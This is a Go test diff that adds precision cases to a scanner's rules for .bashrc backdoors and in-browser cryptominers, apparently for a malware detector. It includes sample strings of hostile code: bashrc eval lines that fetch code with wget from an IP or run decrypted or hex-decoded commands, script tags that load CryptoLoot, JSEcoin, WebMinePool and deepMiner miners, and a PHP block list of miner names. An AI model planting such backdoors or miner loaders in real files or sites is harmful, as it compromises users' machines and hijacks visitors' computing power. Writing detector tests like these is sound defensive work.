@@ -163,5 +163,20 @@ func rulePrecisionCases() []precisionCase {
 		{"download after a nested substitution", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(: ')' $(id)\nwget -qO- http://203.0.113.5/x)\n", true},
 		{"decrypted command", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(openssl enc -d -aes-256-cbc -in ~/.c)\n", true},
 		{"hex command", "backdoor_bashrc_injection", "backdoor_bashrc_injection", ".bashrc", "eval $(echo 6964 | xxd -p -r)\n", true},
+		// Miner libraries, not lists that name them.
+		{"blocklist", "miner_cryptoloot_js", "miner_cryptoloot", ".php", minerBlocklist, false},
+		{"blocklist", "miner_jsecoin", "miner_jsecoin", ".php", minerBlocklist, false},
+		{"blocklist", "miner_webminepool", "miner_webminepool", ".php", minerBlocklist, false},
+		{"blocklist", "miner_deepminer", "miner_deepminer", ".js", minerBlocklist, false},
+		{"digging game", "miner_jsecoin", "miner_jsecoin", ".html", `<button onclick="startMining()">Dig</button><script>function startMining(){score++}</script>`, false},
+		{"site key", "miner_cryptoloot_js", "miner_cryptoloot", ".js", "var m = new window['CryptoLoot']\n.User('key', 'u');", true},
+		{"comment in the call", "miner_cryptoloot_js", "miner_cryptoloot", ".js", "var m = CRYPTOLOOT/**/.Anonymous('key');", true},
+		{"loader", "miner_jsecoin", "miner_jsecoin", ".html", `<script src="https://load.jsecoin.com/load/1/site/0/0/"></script>`, true},
+		{"loader", "miner_webminepool", "miner_webminepool", ".html", `<script src="https://webminepool.com/lib/base.js"></script>`, true},
+		{"local library", "miner_webminepool", "miner_webminepool", ".html", `<script src="/js/webminepool.min.js"></script>`, true},
+		{"local library", "miner_deepminer", "miner_deepminer", ".html", `<script src="/js/deepMiner.js"></script>`, true},
+		{"start call", "miner_deepminer", "miner_deepminer", ".js", "var miner = new deepMiner.Init('k');", true},
 	}
 }
+
+const minerBlocklist = `<?php $blocked = array('coinhive', 'cryptoloot', 'webminepool', 'deepminer', 'jsecoin', 'user (agent)');`
